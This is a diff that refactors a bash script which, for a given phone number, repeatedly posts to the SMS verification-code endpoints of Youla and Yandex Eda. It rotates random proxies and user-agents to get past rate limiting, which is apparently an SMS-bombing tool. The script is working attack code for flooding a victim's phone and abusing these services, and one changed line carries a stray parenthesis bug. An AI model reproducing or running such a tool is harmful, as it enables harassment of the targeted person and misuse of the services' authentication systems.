@@ -41,62 +41,47 @@ while getopts ":hp:x:" option ; do
     esac
 done
 
-#get random user-agent
-function get_useragent() {
-    useragent=$(shuf -n 1 user-agents.txt)
+get_useragent() {
+    user_agent=$(shuf -n 1 user-agents.txt)
 }
-#get random proxy
-function get_proxy() {
+
+get_proxy() {
     proxy=$(shuf -n 1 $proxy_list)
 }
 
-#youla
-function youla() {
+youla() {
     if [ -n "$proxy_list" ]; then
-        get_proxy
-        if curl -m 10 -s --proxy1.0 $proxy https://eth0.me -o /dev/null -w "%{http_code}" | grep -q "200"; then
-            response=$(curl -m 10 -s --proxy1.0 $proxy --user-agent $useragent -X POST https://youla.ru/web-api/auth/request_code --data-urlencode phone="$phonenumber")
-            if [[ $? == 0 ]]; then
-		echo -e "${BWhite}Proxy: $proxy${Color_Off}"
-                echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Youla${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Green}Request sent.${Color_Off}"
-            else
-                echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Youla${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Red}Error!${Color_Off}"
-            fi
+	get_proxy
+	get_useragent
+        if curl -s -f -m 10 --proxy1.0 "$proxy" https://eth0.me -o /dev/null -w "%{http_code}" | grep -q "200"; then
+            curl -s -f -m 10 --proxy1.0 "$proxy" --user-agent "$user_agent" -X POST https://youla.ru/web-api/auth/request_code --data-urlencode phone="$phonenumber"
+            echo -e "${BWhite}Proxy: $proxy${Color_Off}"
+            echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Youla${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Green}Request sent.${Color_Off}"
         else
             echo -e "${Red}Bad proxy! $proxy${Color_Off}"
         fi
     else
-        response=$(curl -m 10 -s --user-agent $useragent -X POST https://youla.ru/web-api/auth/request_code --data-urlencode phone="$phonenumber")
-        if [[ $? == 0 ]]; then
-            echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Youla${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Green}Request sent.${Color_Off}"
-        else
-            echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Youla${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Red}Error!${Color_Off}"
-        fi
+	get_useragent
+        curl -s -f -m 10 --user-agent "$user_agent)" -X POST https://youla.ru/web-api/auth/request_code --data-urlencode phone="$phonenumber"
+        echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Youla${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Green}Request sent.${Color_Off}"
     fi
 }
 
-#yandex eda
-function yandexeda() {
+yandexeda() {
     if [ -n "$proxy_list" ]; then
-        get_proxy
-        if curl -m 10 -s --proxy1.0 $proxy https://eth0.me -o /dev/null -w "%{http_code}" | grep -q "200"; then
-            response=$(curl -m 10 -s --proxy1.0 $proxy --user-agent $useragent -X POST https://eda.yandex/api/v1/user/request_authentication_code --data-urlencode phone="$phonenumber")
-            if [[ $? == 0 ]]; then
-		echo -e "${BWhite}Proxy: $proxy${Color_Off}"
-                echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Yandex Eda${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Green}Request sent.${Color_Off}"
-            else
-                echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Yandex Eda${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Red}Error!${Color_Off}"
-            fi
+	get_proxy
+	get_useragent
+        if curl -s -f -m 10 --proxy1.0 "$proxy" https://eth0.me -o /dev/null -w "%{http_code}" | grep -q "200"; then
+            curl -s -f -m 10 --proxy1.0 "$proxy" --user-agent "$user_agent" -X POST https://eda.yandex/api/v1/user/request_authentication_code --data-urlencode phone="$phonenumber"
+            echo -e "${BWhite}Proxy: $proxy${Color_Off}"
+            echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Yandex Eda${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Green}Request sent.${Color_Off}"
         else
             echo -e "${Red}Bad proxy! $proxy${Color_Off}"
         fi
     else
-        response=$(curl -m 10 -s --user-agent $useragent -X POST https://eda.yandex/api/v1/user/request_authentication_code --data-urlencode phone="$phonenumber")
-        if [[ $? == 0 ]]; then
-            echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Yandex Eda${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Green}Request sent.${Color_Off}"
-        else
-            echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Yandex Eda${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Red}Error!${Color_Off}"
-        fi
+	get_useragent
+        curl -s -f -m 10 --user-agent "$user_agent" -X POST https://eda.yandex/api/v1/user/request_authentication_code --data-urlencode phone="$phonenumber"
+        echo -e "${White}${On_Green}Service:${Color_Off}${White}${On_Red}Yandex Eda${Color_Off} ${Green}|${Color_Off} ${White}Status:${Color_Off} ${Green}Request sent.${Color_Off}"
     fi
 }
 
@@ -110,8 +95,8 @@ if [ -z "$proxy" ] && [ -z "$proxy_list" ]; then
     proxy=""
 fi
 
-if [[ $internet_state -eq 0 ]]; then
-    rm -rf 1
+if curl -s -f -m 10 https://eth0.me -o /dev/null -w "%{http_code}" | grep -q "200"; then
+
     banner
     echo -n -e "${White}${On_Green}User: ${White}${On_Red}" ; whoami
     echo -e "${White}${On_Green}Your IP:${White}${On_Red} $ip${Color_Off}"
